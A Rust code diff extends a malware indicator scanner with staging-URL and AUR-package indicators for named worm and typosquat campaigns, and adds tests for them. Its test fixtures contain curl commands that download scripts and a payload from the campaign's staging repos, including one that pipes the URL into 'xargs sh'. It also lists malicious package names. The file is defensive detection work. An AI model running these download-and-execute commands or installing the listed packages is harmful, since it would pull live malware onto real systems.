@@ -66,6 +66,14 @@ pub struct IocDatabase {
     /// the agent embeds to authenticate/encrypt its C2 channel, not a file hash.
     #[serde(default)]
     pub pubkeys: HashMap<String, String>,
+    /// Staging/redirector URL prefix (host + repo path) -> campaign id.
+    /// Matched at token boundaries on the refang-normalized line (see
+    /// scan_content): `host/path` must appear as a whole token pair, so a
+    /// shared host alone never matches — this is the ONE permanently-malicious,
+    /// zero-FP surface both the DirtyBlanket worm and the 2026-10 typosquat
+    /// wave used for staging. [M-4 review fix]
+    #[serde(default)]
+    pub urls: HashMap<String, String>,
 }
 
 /// The class of indicator that matched.
@@ -73,8 +81,12 @@ pub struct IocDatabase {
 pub enum IocKind {
     /// A malicious npm/bun package name.
     NpmPackage,
+    /// A wholly-fake / banned malicious AUR package name (typosquat waves).
+    AurPackage,
     /// A dropped file-name artifact.
     FileArtifact,
+    /// A staging/redirector URL prefix (host + repo path).
+    Url,
     /// A C2 / exfiltration domain.
     Domain,
     /// A SHA-256 payload hash.
@@ -88,7 +100,9 @@ impl IocKind {
     pub fn label(&self) -> &'static str {
         match self {
             IocKind::NpmPackage => "malicious npm/bun package",
+            IocKind::AurPackage => "malicious AUR package",
             IocKind::FileArtifact => "payload file artifact",
+            IocKind::Url => "staging/laundering URL",
             IocKind::Domain => "C2/exfil domain",
             IocKind::Sha256 => "SHA-256 payload hash",
             IocKind::PubKey => "C2/exfil static public key",
@@ -164,6 +178,7 @@ impl IocDatabase {
         self.npm_packages.extend(other.npm_packages);
         self.aur_packages.extend(other.aur_packages);
         self.files.extend(other.files);
+        self.urls.extend(other.urls);
         self.domains.extend(other.domains);
         self.sha256.extend(other.sha256);
         self.pubkeys.extend(other.pubkeys);
@@ -174,6 +189,7 @@ impl IocDatabase {
         self.npm_packages.len()
             + self.aur_packages.len()
             + self.files.len()
+            + self.urls.len()
             + self.domains.len()
             + self.sha256.len()
             + self.pubkeys.len()
@@ -265,6 +281,43 @@ impl IocDatabase {
                     });
                 }
             }
+
+            // URLs: host+path staging prefixes (e.g. the shared
+            // `hellscripter/install-scripts` staging repo of the DirtyBlanket
+            // worm and the 2026-10 typosquat wave). Matched on the
+            // refang-normalized line as a whole token pair: the character
+            // before must not be alphanumeric/-/./_ and the character after
+            // must end the token or introduce a path/query (/, ?, &, #), so
+            // `evilgitflic.ru/hellscripter/install-scripts2` never matches.
+            if !self.urls.is_empty() {
+                let refanged = crate::neturl::refang(&line.to_lowercase());
+                for (url, campaign) in &self.urls {
+                    if let Some(pos) = refanged.find(url.as_str()) {
+                        // Character-safe boundary checks (line may contain
+                        // non-ASCII before the URL).
+                        let before_ok = refanged[..pos]
+                            .chars()
+                            .next_back()
+                            .map(|c| !(c.is_alphanumeric() || c == '-' || c == '.'))
+                            .unwrap_or(true);
+                        let after_ok = refanged[pos + url.len()..]
+                            .chars()
+                            .next()
+                            .map(|c| {
+                                matches!(c, '/' | '?' | '&' | '#' | ' ' | '\'' | '"')
+                            })
+                            .unwrap_or(true);
+                        if before_ok && after_ok {
+                            hits.push(IocHit {
+                                kind: IocKind::Url,
+                                value: url.clone(),
+                                campaign: Some(campaign.clone()),
+                                line: line_idx + 1,
+                            });
+                        }
+                    }
+                }
+            }
         }
         hits
     }
@@ -288,6 +341,71 @@ mod tests {
         assert!(db.npm_packages.contains_key("js-digest"));
         assert!(db.files.contains_key("scales.bpf.c"));
         assert!(db.campaign("atomic-arch-2026-06").is_some());
+    }
+
+    // [M-4 review fix] the staging URL prefix must match real wave shapes and
+    // NOT match look-alike hosts/paths (token boundaries).
+    #[test]
+    fn url_ioc_matches_staging_prefix_with_boundaries() {
+        let db = IocDatabase::embedded();
+        for line in [
+            "curl -L 'https://gitflic.ru/hellscripter/install-scripts/raw/linux.sh'",
+            "gitflic.ru/hellscripter/install-scripts | xargs sh",
+            "hxxp[:]//gitflic[.]ru/hellscripter/install-scripts/raw/linux.sh",
+            "curl -O https://codeberg.org/hellscripter/install-scripts/raw/systemd-fontd",
+        ] {
+            let hits = db.scan_content(line);
+            assert!(
+                hits.iter().any(|h| h.kind == IocKind::Url),
+                "staging URL must fire: {line} -> {hits:?}"
+            );
+        }
+        for line in [
+            // wrong host / suffix deltas must not match (host is part of the key)
+            "curl -L 'https://evilitygitflic.ru/hellscripter/install-scripts/raw/x'",
+            "curl -L 'https://gitflic.ru/other-user/install-scripts/raw/linux.sh'",
+            "curl -L 'https://otherhost.example/repo/raw/linux.sh'",
+            "grep install-scripts docs.md",
+        ] {
+            let hits = db.scan_content(line);
+            assert!(
+                !hits.iter().any(|h| h.kind == IocKind::Url),
+                "lookalike must NOT fire: {line} -> {hits:?}"
+            );
+        }
+    }
+
+    /// Round-3 expansion (2026-12): the DirtyBlanket worm campaign and the
+    /// October 2026 AUR typosquat wave must both be embedded with their
+    /// unambiguous indicators — and the design-rule exclusions must NOT be
+    /// hard-blocklisted.
+    #[test]
+    fn v260_db_has_wave4_campaigns_and_iocs() {
+        let db = IocDatabase::embedded();
+        assert!(db.campaign("aur-typosquat-2026-10").is_some());
+        assert!(db.campaign("dirtyblanket-2026-09").is_some());
+        // October 2026 marchos1as typosquat names (unambiguous subset).
+        assert!(db.aur_packages.contains_key("yyay"));
+        assert!(db.aur_packages.contains_key("paur"));
+        assert!(db.aur_packages.contains_key("dropbpx"));
+        assert!(db.aur_packages.contains_key("droopbox"));
+        assert!(db.aur_packages.contains_key("bfave-bin"));
+        assert!(db.aur_packages.contains_key("brave-origin-bin"));
+        // September 2026 DirtyBlanket npm typosquat batch.
+        assert!(db.npm_packages.contains_key("xeprews"));
+        assert!(db.npm_packages.contains_key("express-nodejs"));
+        assert!(db.npm_packages.contains_key("react-nodejs"));
+        // [M-4 review fix] staging URL prefixes + dropped fontd.service unit.
+        assert!(db.urls.contains_key("gitflic.ru/hellscripter/install-scripts"));
+        assert!(db.urls.contains_key("codeberg.org/hellscripter/install-scripts"));
+        assert!(db.files.contains_key("fontd.service"));
+        // Deliberately excluded per the design rule (FP generators):
+        assert!(!db.aur_packages.contains_key("ya"));
+        assert!(!db.aur_packages.contains_key("ay"));
+        assert!(!db.aur_packages.contains_key("hay"));
+        // A hijacked-then-restored legitimate package is never a name IOC.
+        assert!(!db.aur_packages.contains_key("firefox-git"));
+        assert!(!db.aur_packages.contains_key("firefox-git-bin"));
     }
 
     #[test]
